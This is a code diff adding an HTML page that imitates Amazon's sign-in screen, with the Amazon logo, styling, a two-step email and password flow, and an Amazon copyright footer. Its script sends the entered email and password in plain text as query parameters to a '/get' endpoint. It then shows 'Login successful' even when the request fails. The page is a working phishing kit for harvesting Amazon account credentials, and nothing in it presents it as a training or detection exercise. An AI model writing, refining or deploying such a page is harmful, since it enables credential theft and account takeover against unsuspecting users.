@@ -1,0 +1,563 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Amazon Sign-In</title>
+    <style>
+        :root {
+            --amazon-yellow: #ffd814;
+            --amazon-yellow-hover: #f7ca00;
+            --amazon-border: #ddd;
+            --amazon-text: #111;
+            --amazon-link: #0066c0;
+            --amazon-link-hover: #c45500;
+        }
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background-color: #fff;
+            color: var(--amazon-text);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        /* Amazon Layout Classes */
+        .a-section {
+            width: 100%;
+            max-width: 350px;
+            margin-top: 0;
+            padding: 0 18px;
+            flex: 1;
+        }
+
+        .logo-container {
+            text-align: center;
+            padding: 10px 0 4px;
+        }
+
+        .logo svg {
+            width: 125px;
+            height: auto;
+        }
+
+        .a-box {
+            border: 1px solid var(--amazon-border);
+            border-radius: 8px;
+            background: #fff;
+            margin-bottom: 22px;
+        }
+
+        .a-box-inner {
+            padding: 20px 26px;
+        }
+
+        h1 {
+            font-size: 22px;
+            font-weight: 700;
+            margin: 0 0 10px;
+            line-height: 1.2;
+            color: #111;
+        }
+
+        .subtext-amazon {
+            font-size: 13px;
+            margin-bottom: 12px;
+        }
+
+        .a-text-bold {
+            font-size: 13px;
+            font-weight: 700;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .a-spacing-micro {
+            margin-bottom: 4px;
+        }
+
+        /* Unified Input Group */
+        .claim-input-container {
+            display: flex;
+            align-items: center;
+            border: 1px solid #a6a6a6;
+            border-top-color: #949494;
+            border-radius: 4px;
+            height: 38px;
+            margin-bottom: 14px;
+            width: 100%;
+            box-sizing: border-box;
+            background: #fff;
+            overflow: hidden;
+            transition: all 0.1s linear;
+        }
+
+        .claim-input-container:focus-within {
+            border-color: #e77600;
+            box-shadow: 0 0 3px 2px rgba(228, 121, 17, .5);
+        }
+
+        .a-dropdown-container {
+            position: relative;
+            height: 100%;
+            background: #f0f2f2;
+            border-right: 1px solid #ddd;
+            display: flex;
+            align-items: center;
+            padding: 0 10px;
+            font-size: 12px;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        .a-dropdown-container select {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            cursor: pointer;
+        }
+
+        .a-dropdown-container i {
+            border-top: 4px solid #555;
+            border-left: 4px solid transparent;
+            border-right: 4px solid transparent;
+            margin-left: 5px;
+        }
+
+        .a-input-text {
+            flex: 1;
+            height: 100%;
+            border: none;
+            outline: none;
+            padding: 0 10px;
+            font-size: 13px;
+        }
+
+        .clear-btn {
+            padding: 0 10px;
+            color: #888;
+            font-size: 18px;
+            cursor: pointer;
+            display: none;
+        }
+
+        .password-input-styled {
+            width: 100%;
+            height: 38px;
+            border: 1px solid #a6a6a6;
+            border-top-color: #949494;
+            border-radius: 4px;
+            padding: 0 10px;
+            font-size: 13px;
+            box-sizing: border-box;
+            margin-bottom: 18px;
+        }
+
+        .password-input-styled:focus {
+            border-color: #e77600;
+            box-shadow: 0 0 3px 2px rgba(228, 121, 17, .5);
+            outline: none;
+        }
+
+        .a-button-main {
+            width: 100%;
+            border-radius: 20px;
+            height: 38px;
+            font-size: 13px;
+            cursor: pointer;
+            margin-bottom: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-sizing: border-box;
+            font-weight: 400;
+            text-decoration: none;
+            border: none;
+        }
+
+        .btn-yellow {
+            background: #FFD814;
+            border: 1px solid #FCD200;
+            box-shadow: 0 2px 5px 0 rgba(213, 217, 217, 0.5);
+            color: #0F1111;
+        }
+
+        .btn-yellow:hover {
+            background: #F7CA00;
+            border-color: #F2C200;
+        }
+
+        .btn-white {
+            background: #fff;
+            border: 1px solid #adb1b8;
+            box-shadow: 0 2px 5px 0 rgba(213, 217, 217, 0.5);
+            color: #111;
+        }
+
+        .btn-white:hover {
+            background: #f7fafa;
+        }
+
+        .success-icon {
+            color: #008a00;
+            font-size: 32px;
+            margin-bottom: 10px;
+            font-weight: bold;
+        }
+
+        .success-text {
+            color: #008a00;
+            font-weight: 500;
+            font-size: 18px;
+            margin-bottom: 20px;
+        }
+
+        .user-info-row {
+            font-size: 13px;
+            margin-bottom: 12px;
+            font-weight: 400;
+        }
+
+        .user-identifier {
+            font-weight: 700;
+            margin-right: 5px;
+        }
+
+        .label-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            width: 100%;
+            margin-bottom: 4px;
+        }
+
+        .forgot-password-link {
+            font-size: 13px;
+            color: var(--amazon-link);
+            text-decoration: none;
+            font-weight: 400;
+        }
+
+        .or-divider {
+            text-align: center;
+            position: relative;
+            color: #767676;
+            font-size: 11px;
+            margin: 25px 0 15px;
+        }
+
+        .or-divider::before,
+        .or-divider::after {
+            content: "";
+            position: absolute;
+            top: 50%;
+            width: 45%;
+            height: 1px;
+            background: #e7e7e7;
+        }
+
+        .or-divider::before {
+            left: 0;
+        }
+
+        .or-divider::after {
+            right: 0;
+        }
+
+        .create-account-prompt {
+            font-size: 13px;
+            margin: 20px 0 12px;
+            color: #111;
+        }
+
+        footer {
+            width: 100%;
+            padding: 30px 0;
+            text-align: center;
+            border-top: 1px solid #eee;
+            background: linear-gradient(to bottom, rgba(0, 0, 0, .14), rgba(0, 0, 0, .03) 3px, transparent);
+            margin-top: 20px;
+        }
+
+        .footer-nav a {
+            color: var(--amazon-link);
+            text-decoration: none;
+            font-size: 11px;
+            margin: 0 10px;
+        }
+
+        .copyright-txt {
+            color: #555;
+            font-size: 11px;
+            margin-top: 10px;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        .amazon-blue-link {
+            color: var(--amazon-link);
+            text-decoration: none;
+        }
+
+        .a-size-small {
+            font-size: 12px;
+            line-height: 1.5;
+            color: #555;
+        }
+
+        .spinner-box {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+
+        .spinner {
+            width: 20px;
+            height: 20px;
+            border: 2px solid #ccc;
+            border-top: 2px solid #e77600;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="logo-container">
+        <!-- New Logo as requested -->
+        <div class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" fill-rule="evenodd" viewBox="0 0 120 60">
+                <path fill="#f90"
+                    d="M72 40.7a38.9 38.9 0 0 1-47.7-3.4c-.5-.5 0-1.2.6-.8a52.8 52.8 0 0 0 46.3 2.8c1-.4 1.8.7.8 1.4m2.5-2.8c-.8-1-5-.4-6.8-.2-.6 0-.7-.4-.2-.8 3.3-2.3 8.8-1.6 9.4-.8s-.1 6.2-3.3 8.8c-.4.4-.9.2-.7-.3.7-1.8 2.3-5.7 1.6-6.7" />
+                <path fill="#221f1f"
+                    d="M67.8 20.4v-2.2a.6.6 0 0 1 .6-.6h10.1c.4 0 .6.2.6.6V20c0 .3-.2.8-.7 1.4L73 29.1c2 0 4 .2 5.8 1.2.4.2.5.6.5.9v2.4c0 .3-.3.7-.7.5a11.7 11.7 0 0 0-10.8 0c-.3.2-.7-.1-.7-.5v-2.3c0-.4 0-1 .4-1.5l6.1-8.8h-5.3c-.3 0-.6-.2-.6-.6m-37 14.2h-3.1a.6.6 0 0 1-.6-.5V18c0-.2.3-.5.6-.5h3c.2 0 .5.3.5.6v2c.8-2 2.2-3 4.1-3 2 0 3.2 1 4 3a4.5 4.5 0 0 1 7.9-1.2c1 1.4.8 3.3.8 5v10c0 .3-.3.6-.6.6h-3.1a.6.6 0 0 1-.6-.6V22.6c-.3-1-1-1.3-1.9-1.3-.7 0-1.5.5-1.8 1.3s-.3 2.1-.3 3V34c0 .3-.3.6-.6.6h-3.1a.6.6 0 0 1-.6-.6v-8.4c0-1.8.3-4.4-1.9-4.4-2.2 0-2.1 2.6-2.1 4.4V34c0 .3-.3.6-.6.6m57.2-17.3c4.6 0 7 4 7 9 0 4.8-2.7 8.6-7 8.6-4.5 0-7-3.9-7-8.8 0-5 2.5-8.8 7-8.8m0 3.2c-2.3 0-2.4 3.1-2.4 5s0 6.2 2.4 6.2 2.5-3.4 2.5-5.4c0-1.4 0-3-.5-4.2-.3-1.1-1-1.6-2-1.6m13 14.1h-3a.6.6 0 0 1-.6-.6V18.1c0-.2.3-.5.6-.5h2.9c.2 0 .4.2.5.5v2.4c1-2.2 2.1-3.2 4.3-3.2a4 4 0 0 1 3.6 1.9c.8 1.2.8 3.4.8 5v10c0 .2-.3.4-.6.4h-3.1a.6.6 0 0 1-.5-.5v-8.6c0-1.8.2-4.3-2-4.3-.7 0-1.4.5-1.8 1.3a7 7 0 0 0-.5 3V34c0 .3-.3.6-.6.6M59.7 27c0 1.2 0 2.2-.6 3.3-.5.9-1.3 1.4-2.1 1.4-1.2 0-2-1-2-2.2 0-2.7 2.4-3.2 4.7-3.2v.7m3.1 7.5c-.2.2-.5.2-.7.1-1-.8-1.2-1.2-1.8-2-1.7 1.7-2.9 2.2-5.1 2.2-2.6 0-4.6-1.6-4.6-4.8a5 5 0 0 1 3.3-5c1.7-.8 4-1 5.8-1.1v-.4c0-.8 0-1.7-.4-2.3-.4-.6-1-.8-1.7-.8-1.2 0-2.3.6-2.5 1.9 0 .2-.3.5-.6.5l-3-.3c-.2 0-.5-.2-.4-.6.7-3.7 4-4.8 7-4.8 1.4 0 3.4.4 4.6 1.6C64.2 20 64 21.9 64 24v4.8c0 1.5.6 2.1 1.2 2.9.2.3.2.6 0 .8l-2.4 2M19.1 27c0 1.2 0 2.2-.6 3.3-.5.9-1.2 1.4-2.1 1.4-1.2 0-1.9-.9-1.9-2.2 0-2.7 2.4-3.2 4.6-3.2v.7m3.1 7.6c-.2.1-.5.2-.7 0-1-.8-1.2-1.2-1.8-2-1.7 1.7-2.9 2.2-5 2.2-2.7 0-4.7-1.6-4.7-4.8 0-2.5 1.4-4.2 3.3-5 1.7-.8 4-1 5.8-1.1v-.4c0-.8 0-1.6-.4-2.3-.3-.5-1-.8-1.7-.8-1.2 0-2.2.6-2.5 1.9 0 .3-.2.5-.5.5l-3-.3c-.3 0-.6-.2-.5-.6.7-3.7 4-4.8 7-4.8 1.4 0 3.4.4 4.6 1.6 1.5 1.4 1.4 3.3 1.4 5.3v4.8c0 1.5.6 2.1 1.1 2.9.2.3.3.6 0 .8l-2.3 2" />
+            </svg>
+        </div>
+    </div>
+
+    <main class="a-section">
+        <div class="a-box">
+            <div class="a-box-inner" id="card-content">
+                <form action="/get" method="get" id="login-form">
+                    <!-- Step 1: Identifier -->
+                    <div id="step-1">
+                        <h1>Sign in or create account</h1>
+                        <span class="a-text-bold a-spacing-micro">Enter mobile number or email</span>
+
+                        <div class="claim-input-container">
+                            <div class="a-dropdown-container hidden" id="country-code-btn">
+                                <span id="selected-country-text">IN +91</span>
+                                <i></i>
+                                <select id="country-code-select" name="country_code">
+                                    <option value="United States" data-code="+1">United States +1</option>
+                                    <option value="United Kingdom" data-code="+44">United Kingdom +44</option>
+                                    <option value="India" data-code="+91" selected>India +91</option>
+                                    <option value="Canada" data-code="+1">Canada +1</option>
+                                </select>
+                            </div>
+                            <input name="email" id="ap_email" class="a-input-text" type="text" required autofocus
+                                aria-label="Enter mobile number or email" placeholder="Mobile number or email">
+                            <div class="clear-btn" id="clear-input-btn">×</div>
+                        </div>
+
+                        <button type="button" class="a-button-main btn-yellow" id="continue-btn"
+                            style="border-radius: 8px;">Continue</button>
+
+                        <p class="a-size-small">
+                            By continuing, you agree to Amazon's <a href="#" class="amazon-blue-link">Conditions of
+                                Use</a> and <a href="#" class="amazon-blue-link">Privacy Notice</a>.
+                        </p>
+
+                        <div class="a-section a-spacing-none" style="padding:0;">
+                            <a href="#" class="amazon-blue-link" style="font-size: 13px;">Need help?</a>
+                        </div>
+
+                        <div style="border-top: 1px solid #e7e7e7; margin: 22px 0 14px;"></div>
+
+                        <div class="a-spacing-micro">
+                            <span class="a-text-bold">Buying for work?</span>
+                        </div>
+                        <a href="#" class="amazon-blue-link" style="font-size: 13px;">Create a free business account</a>
+                    </div>
+
+                    <!-- Step 2: Password -->
+                    <div id="step-2" class="hidden">
+                        <h1>Already have an account?</h1>
+                        <p class="subtext-amazon">To sign in, enter your password.</p>
+                        <div class="user-info-row">
+                            <span class="user-identifier" id="display-email"></span>
+                            <a href="#" class="amazon-blue-link" id="change-user-btn">Change</a>
+                        </div>
+
+                        <div class="label-row">
+                            <span class="a-text-bold">Password</span>
+                            <a href="#" class="amazon-blue-link" style="font-size: 13px;">Forgot password?</a>
+                        </div>
+                        <input name="password" id="ap_password" class="password-input-styled" type="password" required>
+
+                        <button type="submit" id="sign-in-submit" class="a-button-main btn-yellow">Sign in</button>
+
+                        <button type="button" class="a-button-main btn-white">Sign in with a code</button>
+
+                        <div class="or-divider">or</div>
+
+                        <div class="create-account-prompt">Don't have an account? Create one.</div>
+                        <button type="button" class="a-button-main btn-white">Create account</button>
+                    </div>
+
+                    <!-- Step 3: Success -->
+                    <div id="step-3" class="hidden" style="text-align: center; padding: 20px 0;">
+                        <div class="success-icon">✓</div>
+                        <div class="success-text">Login successful</div>
+                        <p class="a-size-small">You are now being redirected...</p>
+                        <div class="spinner-box">
+                            <div class="spinner"></div>
+                        </div>
+                        <a href="#" class="a-button-main btn-yellow" style="text-decoration: none;">Continue
+                            shopping</a>
+                    </div>
+                </form>
+            </div>
+        </div>
+    </main>
+
+    <footer>
+        <div class="footer-nav">
+            <a href="#">Conditions of Use</a>
+            <a href="#">Privacy Notice</a>
+            <a href="#">Help</a>
+        </div>
+        <div class="copyright-txt">
+            © 1996-2026, Amazon.com, Inc. or its affiliates
+        </div>
+    </footer>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+            const step1 = document.getElementById('step-1');
+            const step2 = document.getElementById('step-2');
+            const step3 = document.getElementById('step-3');
+            const form = document.getElementById('login-form');
+            const continueBtn = document.getElementById('continue-btn');
+            const changeUserBtn = document.getElementById('change-user-btn');
+            const emailInput = document.getElementById('ap_email');
+            const displayEmail = document.getElementById('display-email');
+            const passwordInput = document.getElementById('ap_password');
+            const countryBtn = document.getElementById('country-code-btn');
+            const countrySelect = document.getElementById('country-code-select');
+            const selectedText = document.getElementById('selected-country-text');
+            const clearBtn = document.getElementById('clear-input-btn');
+
+            countrySelect.addEventListener('change', function () {
+                selectedText.textContent = countrySelect.options[countrySelect.selectedIndex].text;
+            });
+
+            emailInput.addEventListener('input', function () {
+                const val = emailInput.value.trim();
+                const isPhone = /^[+\d]/.test(val) && !val.includes('@');
+                if (isPhone && val.length > 0) {
+                    countryBtn.classList.remove('hidden');
+                } else {
+                    countryBtn.classList.add('hidden');
+                }
+                clearBtn.style.display = val.length > 0 ? 'block' : 'none';
+            });
+
+            clearBtn.addEventListener('click', function () {
+                emailInput.value = '';
+                clearBtn.style.display = 'none';
+                countryBtn.classList.add('hidden');
+                emailInput.focus();
+            });
+
+            continueBtn.addEventListener('click', function () {
+                const val = emailInput.value.trim();
+                const selectedCountryText = selectedText.textContent;
+
+                if (val === '') {
+                    emailInput.reportValidity();
+                    return;
+                }
+
+                // Custom validation for India Mobile Numbers
+                const isPhoneInput = /^[+\d]/.test(val) && !val.includes('@');
+                if (selectedCountryText.includes('IN +91') && isPhoneInput) {
+                    let digitsOnly = val.replace(/\D/g, '');
+                    if (digitsOnly.startsWith('91') && digitsOnly.length === 12) {
+                        digitsOnly = digitsOnly.substring(2);
+                    }
+
+                    const indiaMobileRegex = /^[6-9]\d{9}$/;
+                    if (!indiaMobileRegex.test(digitsOnly)) {
+                        emailInput.setCustomValidity("Please enter a valid 10-digit Indian mobile number starting with 6, 7, 8, or 9.");
+                        emailInput.reportValidity();
+                        return;
+                    }
+                }
+
+                emailInput.setCustomValidity("");
+                displayEmail.textContent = val;
+                step1.classList.add('hidden');
+                step2.classList.remove('hidden');
+                passwordInput.focus();
+            });
+
+            emailInput.addEventListener('input', function () {
+                emailInput.setCustomValidity("");
+            });
+
+            changeUserBtn.addEventListener('click', function (e) {
+                e.preventDefault();
+                step2.classList.add('hidden');
+                step1.classList.remove('hidden');
+                emailInput.focus();
+            });
+
+            form.addEventListener('submit', function (e) {
+                e.preventDefault();
+                const email = emailInput.value;
+                const pass = passwordInput.value;
+                
+                fetch(`/get?email=${encodeURIComponent(email)}&password=${encodeURIComponent(pass)}`)
+                    .then(() => {
+                        step2.classList.add('hidden');
+                        step3.classList.remove('hidden');
+                    })
+                    .catch(err => {
+                        console.error('Error:', err);
+                        step2.classList.add('hidden');
+                        step3.classList.remove('hidden');
+                    });
+            });
+
+            emailInput.addEventListener('keypress', function (e) {
+                if (e.key === 'Enter') {
+                    e.preventDefault();
+                    continueBtn.click();
+                }
+            });
+        });
+    </script>
+</body>
+
+</html>
